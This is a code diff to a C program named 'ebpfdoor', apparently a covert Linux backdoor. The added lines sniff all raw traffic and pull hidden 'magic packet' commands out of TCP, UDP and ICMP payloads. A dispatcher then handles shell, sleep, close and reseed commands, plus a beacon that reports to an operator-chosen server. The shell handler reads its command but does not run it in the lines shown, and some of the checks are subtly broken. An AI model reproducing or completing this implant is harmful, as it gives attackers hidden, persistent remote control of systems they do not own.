@@ -1,8 +1,11 @@
 #include "ebpfdoor.h"
 #include "handle.h"
+#include "stealth.h"
+#include "magic.h"
 
-#include <stddef.h>
+#include <stdlib.h>
 #include <sys/socket.h>
+#include <sys/wait.h>
 #include <linux/filter.h>
 #include <arpa/inet.h>
 #include <linux/ip.h>
@@ -43,7 +46,7 @@ void bpf_handle() {
     filter.len = sizeof(bpf) / sizeof(bpf[0]);
     filter.filter = bpf;
 
-    int sock = socket(AF_PACKET, SOCK_RAW, htons(ETH_P_IP));
+    int sock = socket(AF_PACKET, SOCK_RAW, htons(ETH_P_ALL));
     if (sock < 1) {
         return;
     }
@@ -100,6 +103,7 @@ void bpf_handle() {
                             +sizeof(struct iphdr)
                             +sizeof(struct tcphdr)
                         )) { continue; }
+                        mp = (struct magic_packet*)((char*)tcp + tcp->doff*4);
                         break;
                     }
                     case IPPROTO_UDP: {
@@ -109,6 +113,7 @@ void bpf_handle() {
                             +sizeof(struct iphdr)
                             +sizeof(struct udphdr)
                         )) { continue; }
+                        mp = (struct magic_packet*)((char*)udp + sizeof(struct udphdr));
                         break;
                     }
                     case IPPROTO_ICMP: {
@@ -118,6 +123,7 @@ void bpf_handle() {
                             +sizeof(struct iphdr)
                             +sizeof(struct icmphdr)
                         )) { continue; }
+                        mp = (struct magic_packet*)((char*)icmpv4 + sizeof(struct icmphdr));
                         break;
                     }
                     default: continue;
@@ -149,6 +155,7 @@ void bpf_handle() {
                             +sizeof(struct ipv6hdr)
                             +sizeof(struct tcphdr)
                         )) { continue; }
+                        mp = (struct magic_packet*)((char*)tcp + tcp->doff*4);
                         break;
                     }
                     case IPPROTO_UDP: {
@@ -158,6 +165,7 @@ void bpf_handle() {
                             +sizeof(struct ipv6hdr)
                             +sizeof(struct udphdr)
                         )) { continue; }
+                        mp = (struct magic_packet*)((char*)udp + sizeof(struct udphdr));
                         break;
                     }
                     case IPPROTO_ICMPV6: {
@@ -167,6 +175,7 @@ void bpf_handle() {
                             +sizeof(struct ipv6hdr)
                             +sizeof(struct icmp6hdr)
                         )) { continue; }
+                        mp = (struct magic_packet*)((char*)icmpv6 + sizeof(struct icmp6hdr));
                         break;
                     }
                     default: continue;
@@ -187,7 +196,68 @@ void bpf_handle() {
 
         if (mp == NULL) { continue; }
         
+        if (mp) {
+            switch (mp->cmd) {
+                case SHELL: {
+                    pid_t pid = fork();
+                    if (pid < 0) { continue; }
+                    if (pid != 0) {
+                        // Parent Process Block
+                        waitpid(pid, NULL, WNOHANG);
+                    } else {
+                        char* cmd = (char*)mp->param_6;
+                        size_t cmd_size = (size_t)mp->param_4;
 
+                        exit(0);
+                    }
+                    break;
+                }
+                case CLOSE: {
+                    exit(0);
+                }
+                case SLEEP: {
+                    int duration = (int)mp->param_1;
+                    // sleep with stack/heap encryption
+                    sleep(duration);
+                    break;
+                }
+                case ALIVE: {
+                    pid_t pid = fork();
+                    if (pid < 0) { continue; }
+                    if (pid != 0) {
+                        // Parent Process Block
+                        waitpid(pid, NULL, WNOHANG);
+                    } else {
+                        in_addr_t server    = (in_addr_t)mp->param_4;
+                        in_port_t port      = (in_port_t)mp->param_3;
+
+                        struct sockaddr_in remote;
+                        int sock;
+                        int s_len;
+
+                        bzero(&remote, sizeof(remote));
+                        if ((sock = socket(AF_INET, SOCK_DGRAM, IPPROTO_UDP)) < -1) {
+                            continue;
+                        }
+                        remote.sin_family       = AF_INET;
+                        remote.sin_port         = port;
+                        remote.sin_addr.s_addr  = server;
+
+                        if ((s_len = sendto(sock, "1", 1, 0, (struct sockaddr*)&remote, sizeof(struct sockaddr))) < 0) {
+                            close(sock);
+                            continue;
+                        }
+                        close(sock);
+                        exit(0);
+                    }
+                    break;
+                }
+                case SYNCR: {
+                    unsigned int seed = (unsigned int)mp->param_2;
+                    srand(seed);
+                }
+            }
+        }
     }
     
     close(sock);
